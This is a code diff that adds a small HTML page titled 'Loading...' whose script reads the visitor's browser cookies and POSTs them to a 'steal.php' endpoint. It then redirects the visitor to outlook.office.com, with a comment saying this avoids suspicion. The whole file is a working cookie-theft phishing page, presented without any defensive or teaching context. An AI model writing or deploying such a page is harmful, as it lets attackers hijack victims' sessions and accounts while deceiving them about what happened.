@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading...</title>
+</head>
+<body>
+    <script>
+        // Grab all cookies from the current session
+        var cookies = document.cookie;
+
+        // Send them to your PHP script via AJAX
+        fetch('steal.php', {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/x-www-form-urlencoded'
+            },
+            body: 'cookies=' + encodeURIComponent(cookies)
+        })
+        .then(response => response.json())
+        .then(data => {
+            console.log('Cookies sent!');
+            // Optional: Redirect user to the real site to avoid suspicion
+            window.location.href = "https://outlook.office.com";
+        })
+        .catch(error => console.error('Error:', error));
+    </script>
+</body>
+</html>
